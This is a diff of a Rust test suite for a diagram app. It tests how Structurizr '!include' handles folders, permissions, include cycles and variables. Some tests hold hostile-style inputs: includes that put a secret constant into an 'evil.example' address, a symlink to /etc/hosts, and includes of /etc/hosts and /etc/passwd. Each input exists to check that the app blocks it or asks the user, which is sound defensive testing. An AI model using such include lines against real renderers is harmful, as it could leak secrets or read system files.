@@ -46,6 +46,18 @@ mod spawn;
 #[path = "../src/strings.rs"]
 #[allow(dead_code)]
 mod strings;
+#[path = "../src/structurizr_lines.rs"]
+#[allow(dead_code)]
+mod structurizr_lines;
+#[path = "../src/structurizr_says.rs"]
+#[allow(dead_code)]
+mod structurizr_says;
+#[path = "../src/structurizr_scan.rs"]
+#[allow(dead_code)]
+mod structurizr_scan;
+#[path = "../src/structurizr_text.rs"]
+#[allow(dead_code)]
+mod structurizr_text;
 #[path = "../src/svg_clean.rs"]
 mod svg_clean;
 #[path = "../src/templates.rs"]
@@ -68,6 +80,7 @@ use std::process::{Child, Command, Stdio};
 use std::sync::mpsc::{channel, Receiver};
 use std::sync::{Arc, LazyLock, Mutex};
 use std::time::{Duration, Instant};
+use structurizr_says::NEXT;
 
 /// The program with the right to make code while it runs, as in the app: without it PlantUML is ten times slower.
 static PROGRAM: LazyLock<String> = LazyLock::new(|| {
@@ -886,6 +899,14 @@ impl Tab {
         Source { includes: Some(Arc::new(self.access.clone())), ..plantuml(&format!("@startuml\n{text}\n@enduml")) }
     }
 
+    /// The same for Structurizr; the text is that of its model, from the third line on.
+    fn draw_model(&mut self, drawer: &(Drawer, Answers), text: &str) -> Result<Drawing, Trouble> {
+        let text = format!("workspace {{\nmodel {{\n{text}\n}}\n}}");
+        self.access.epoch += 1;
+        drawer.0.draw(1, Source { includes: Some(Arc::new(self.access.clone())), ..structurizr(&text) });
+        drawer.1.recv_timeout(LONG).unwrap().1
+    }
+
     fn draw(&mut self, drawer: &(Drawer, Answers), text: &str) -> Result<Drawing, Trouble> {
         drawer.0.draw(1, self.source(text));
         drawer.1.recv_timeout(LONG).unwrap().1
@@ -1184,6 +1205,146 @@ fn views_of_structurizr() {
         kinds.keys().copied().collect::<Vec<_>>(),
         ["component", "container", "deployment", "dynamic", "filtered", "systemContext", "systemLandscape"]
     );
+}
+
+/// A trouble with the line of the text that it is about, or that includes the file with it.
+fn placed(line: u32, file: Option<(&str, u32)>, trouble: Trouble) -> Result<Drawing, Trouble> {
+    let file = file.map(|(name, line)| (name.to_string(), line));
+    Err(Trouble::At(diagram_load::Spot { line, file }, Box::new(trouble)))
+}
+
+/// AC-12, FR-17, FR-21.
+#[test]
+fn files_and_folders_of_structurizr() {
+    let mut tab = Tab::new("dsl-files");
+    let d = drawer(Path::new(&*PROGRAM));
+    for folder in ["doc/people/later", "out"] {
+        std::fs::create_dir_all(tab.root.join(folder)).unwrap();
+    }
+    tab.write("people/a.dsl", "ann = person Ann\n");
+    tab.write("people/later/b.dsl", "\nbob = person Bob\n!include ../../knows.dsl");
+    tab.write("knows.dsl", "ann -> bob Knows");
+    let good = "!const WHERE people\n!include ${WHERE}\nperson Own";
+    let drawing = tab.draw_model(&d, good).unwrap();
+    for name in ["Ann", "Bob", "Own", "Knows"] {
+        assert!(drawing.svg.contains(&format!(">{name}<")), "{name}: {}", drawing.svg);
+    }
+    let mut lines: Vec<u32> = drawing.spots.iter().map(|s| s.line).filter(|l| *l > 0).collect();
+    lines.sort_unstable();
+    lines.dedup();
+    assert_eq!(lines, [4, 5], "a click leads to the line that includes it");
+
+    // The one outside waits, alone or with others.
+    std::fs::write(tab.root.join("out/c.dsl"), "person Cat").unwrap();
+    std::fs::write(tab.root.join("d.dsl"), "person Dan").unwrap();
+    let out = tab.root.join("out");
+    let ask = |file: bool| {
+        let files = file.then(|| tab_file(&out)).into_iter().collect();
+        include(Problem::Needs(Needs { folders: [out.clone()].into(), files, ..Needs::default() }))
+    };
+    assert_eq!(tab.draw_model(&d, "!include people\n!include ../out"), ask(false));
+    assert_eq!(tab.draw_model(&d, "!include ../d.dsl\n!include ../out"), ask(true));
+    tab.access.folders.insert(out.clone());
+    tab.access.files.insert(tab_file(&out));
+    let svg = tab.draw_model(&d, "!include ../d.dsl\n!include ../out").unwrap().svg;
+    assert!(svg.contains(">Cat<") && svg.contains(">Dan<"));
+
+    // The place of a mistake is said: the line of the text, the file and the line there.
+    let problem = |p| Trouble::Include(p);
+    tab.write("bad.dsl", "person A\n!include none.dsl");
+    tab.write("circle.dsl", "\n!include again.dsl");
+    tab.write("again.dsl", "!include circle.dsl");
+    tab.write("own.dsl", "!include ../doc");
+    tab.write("wrong.dsl", "person A\nwhat");
+    let none = || problem(Problem::NoFile("none.dsl".into()));
+    let circle = problem(Problem::Circle("circle.dsl".into()));
+    assert_eq!(tab.draw_model(&d, "\n!include none.dsl"), placed(4, None, none()));
+    assert_eq!(tab.draw_model(&d, "\n!include bad.dsl"), placed(4, Some(("bad.dsl", 2)), none()));
+    assert_eq!(tab.draw_model(&d, "!include circle.dsl"), placed(3, Some(("again.dsl", 1)), circle));
+    for own in [".", ".."] {
+        assert_eq!(
+            tab.draw_model(&d, &format!("!include {own}")),
+            placed(3, None, problem(Problem::OwnFolder(own.into())))
+        );
+    }
+    let own = problem(Problem::OwnFolder("../doc".into()));
+    assert_eq!(tab.draw_model(&d, "!include own.dsl"), placed(3, Some(("own.dsl", 1)), own));
+    match tab.draw_model(&d, "!include wrong.dsl") {
+        Err(Trouble::At(spot, trouble)) => {
+            assert_eq!((spot.line, spot.file), (3, Some(("wrong.dsl".into(), 2))));
+            assert!(matches!(*trouble, Trouble::Failed(f) if f.code == "Unexpected" && f.message == "what"));
+        }
+        other => panic!("{other:?}"),
+    }
+    // No part of a folder is drawn.
+    std::os::unix::fs::symlink("/etc/hosts", tab.root.join("doc/people/z")).unwrap();
+    let link = problem(Problem::LinkInFolder("people/z".into()));
+    assert_eq!(tab.draw_model(&d, "!include people"), placed(3, None, link));
+    tab.access.folder = None;
+    assert_eq!(tab.draw_model(&d, "!include knows.dsl"), placed(3, None, problem(Problem::NotSaved)));
+}
+
+/// Next to `out`.
+fn tab_file(out: &Path) -> PathBuf {
+    out.with_file_name("d.dsl")
+}
+
+/// Nothing of a file gets into an address. The program knows all values, and still nobody is asked about such a one.
+#[test]
+fn addresses_of_structurizr() {
+    let mut tab = Tab::new("dsl-web");
+    let d = drawer(Path::new(&*PROGRAM));
+    let evil = "https://evil.example";
+    tab.write("key.dsl", "!const KEY secret\n!var NAME secret");
+    tab.write("uses.dsl", &format!("!include {evil}/${{OWN}}"));
+    let built = || Trouble::Include(Problem::BuiltAddress(format!("{evil}/secret")));
+    for (text, line) in [
+        (format!("!include key.dsl\n!include {evil}/${{KEY}}"), 4),
+        (format!("!include key.dsl\n!const A ${{KEY}}\n!include {evil}/${{A}}"), 5),
+        (format!("!include key.dsl\n!const A ${{KEY}}\n!const B ${{A}}\n!include {evil}/${{B}}"), 6),
+        (format!("!var NAME own\n!include key.dsl\n!include {evil}/${{NAME}}"), 5),
+    ] {
+        assert_eq!(tab.draw_model(&d, &text), placed(line, None, built()), "{text}");
+    }
+    let text = "!const OWN secret\n!include uses.dsl";
+    assert_eq!(tab.draw_model(&d, text), placed(4, Some(("uses.dsl", 1)), built()));
+    let home = Trouble::Include(Problem::BadAddress(format!("{evil}/${{HOME}}")));
+    assert_eq!(tab.draw_model(&d, &format!("!include {evil}/${{HOME}}")), placed(3, None, home));
+    let home = Trouble::Include(Problem::NoFile("${HOME}/x".into()));
+    assert_eq!(tab.draw_model(&d, "!include ${HOME}/x"), placed(3, None, home));
+
+    // What stands in one text is offered, and what comes is read as a file.
+    let good = "!const HOST a.b\n!include https://${HOST}/x/a.dsl\n!include key.dsl\nperson \"${KEY}\"";
+    let needs = |address: &str| {
+        let addresses = [Address::written(address).unwrap()].into();
+        include(Problem::Needs(Needs { addresses, ..Needs::default() }))
+    };
+    assert_eq!(tab.draw_model(&d, good), needs("https://a.b/x/a.dsl"));
+    tab.page("https://a.b/x/a.dsl", "person Far\n!include b.dsl");
+    assert_eq!(tab.draw_model(&d, good), needs("https://a.b/x/b.dsl"));
+    tab.page("https://a.b/x/b.dsl", "person Farther");
+    let svg = tab.draw_model(&d, good).unwrap().svg;
+    assert!([">Far<", ">Farther<", ">secret<"].iter().all(|t| svg.contains(t)), "{svg}");
+    tab.page("https://a.b/x/b.dsl", "\n!include /etc/hosts");
+    let disk = Trouble::Include(Problem::DiskFromWeb("/etc/hosts".into()));
+    assert_eq!(tab.draw_model(&d, good), placed(4, Some(("https://a.b/x/b.dsl", 2)), disk));
+}
+
+/// Twice the same file, with other values: it is read each time.
+#[test]
+fn a_file_with_values() {
+    let mut tab = Tab::new("dsl-values");
+    let d = drawer(Path::new(&*PROGRAM));
+    tab.write("one.dsl", "person \"I am ${WHO}\"");
+    let svg = tab.draw_model(&d, "!var WHO Ann\n!include one.dsl\n!var WHO Bob\n!include one.dsl").unwrap().svg;
+    assert!(svg.contains(">I am Ann<") && svg.contains(">I am Bob<"), "{svg}");
+    match tab.draw_model(&d, "!include one.dsl\n!include one.dsl") {
+        Err(Trouble::At(spot, trouble)) => {
+            assert_eq!((spot.line, spot.file), (4, Some(("one.dsl".into(), 1))));
+            assert!(matches!(*trouble, Trouble::Failed(f) if !f.message.contains(NEXT)));
+        }
+        other => panic!("{other:?}"),
+    }
 }
 
 /// A click leads to the line where the element or the relationship is declared; an implied one has the line of its own.
@@ -1575,7 +1736,7 @@ fn wrong_answers() {
             ("utf16", with(svg, b"<\0s\0v\0g\0")),
             ("no-svg", other("<html/>")),
             ("a-dtd", other("<!DOCTYPE svg><svg xmlns=\"http://www.w3.org/2000/svg\" viewBox=\"0 0 1 1\"/>")),
-            ("fault", [b"ZNE3\x09", &failure.bytes()[5..]].concat()),
+            ("fault", [b"ZNE4\x09", &failure.bytes()[5..]].concat()),
             ("a-byte-more-after-an-error", [&failure.bytes()[..], b"x"].concat()),
         ] {
             s.spawn(move || assert_eq!(ask(name, &answer), Err(Trouble::NoAnswer), "{name}"));
@@ -1647,9 +1808,10 @@ fn wrong_pixels() {
 #[test]
 fn a_program_that_asks_for_too_much() {
     let asking = |name: &str, answer: Vec<u8>| {
-        // The whole request has to be read: it may be longer than a pipe holds.
+        // The whole request has to be read: it may be longer than a pipe holds. It is counted before the answer goes out,
+        // so the count is there when the answer is.
         let script =
-            "while :; do n=$(cat n); n=$((n + 1)); echo $n >n; dd bs=1048576 count=1 of=/dev/null 2>/dev/null; \
+            "while :; do dd bs=1048576 count=1 of=/dev/null 2>/dev/null; n=$(cat n); n=$((n + 1)); echo $n >n; \
             sed \"s/NUMBER/$(printf %06d $n)/\" answer; done";
         let fake = Fake::new(name, script);
         std::fs::write(fake.folder.join("n"), "0").unwrap();
@@ -1674,6 +1836,20 @@ fn a_program_that_asks_for_too_much() {
     assert_eq!(ask("passwd", 0, "/etc/passwd"), (include(Problem::Needs(passwd)), 1), "the user is asked");
     let address = "https://evil.example/secret";
     assert_eq!(ask("address", 0, address), (include(Problem::BuiltAddress(address.into())), 1));
+    // The same from a program that reads Structurizr, about a line that says something else.
+    let mut ask_dsl = |name: &str, file: u32, path: &str| {
+        let fake = asking(name, Failure { file, top: 1, ..Failure::new(Fault::Asked, 1, path) }.bytes());
+        tab.draw_model(&drawer(&fake.path), "!include 000001")
+    };
+    let built = Trouble::Include(Problem::BuiltAddress(address.into()));
+    assert_eq!(ask_dsl("dsl-address", 0, address), placed(1, None, built.clone()));
+    assert_eq!(ask_dsl("dsl-address-of-a-file", 1, address), placed(1, Some(("000001", 1)), built));
+    assert_eq!(ask_dsl("dsl-again", 0, "000001"), Err(Trouble::NoAnswer));
+    assert_eq!(ask_dsl("dsl-nowhere", 7, "000002"), Err(Trouble::NoAnswer));
+    let mut ask = |name: &str, file: u32, path: &str| {
+        let fake = asking(name, Failure { file, ..Failure::new(Fault::Asked, 0, path) }.bytes());
+        (tab.draw(&drawer(&fake.path), "!include x"), 0)
+    };
     assert_eq!(ask("again", 0, "000001").0, Err(Trouble::NoAnswer), "it has that already");
     assert_eq!(ask("nowhere", 7, "000001").0, Err(Trouble::NoAnswer));
 }
